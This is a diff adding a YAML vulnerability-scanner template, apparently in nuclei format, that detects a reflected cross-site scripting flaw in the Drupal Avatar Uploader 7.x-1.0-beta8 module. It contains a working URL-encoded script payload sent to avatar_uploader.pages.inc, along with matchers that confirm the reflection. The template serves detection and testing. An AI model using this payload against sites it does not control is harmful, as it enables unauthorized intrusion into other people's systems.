@@ -1,0 +1,38 @@
+id: drupal-avatar-xss
+name: Drupal Avatar Uploader - Cross-Site Scripting
+author: bywalks
+severity: high
+description: Drupal Avatar Uploader v7.x-1.0-beta8 plugin contains a cross-site scripting vulnerability in the slider import search feature and tab parameter via plugin settings.
+tags:
+- xss
+- drupal
+- edb
+- packetstorm
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/50841
+- https://packetstormsecurity.com/files/166409/Drupal-Avatar-Upload-7.x-1.0-beta8-Cross-Site-Scripting.html
+info:
+  cwe-id: CWE-80
+  cvss-score: 7.2
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /avatar_uploader.pages.inc?file=%3Cscript%3Ealert(document.domain)%3C%2Fscript%3E
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - <div><script>alert(document.domain)</script></div>
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
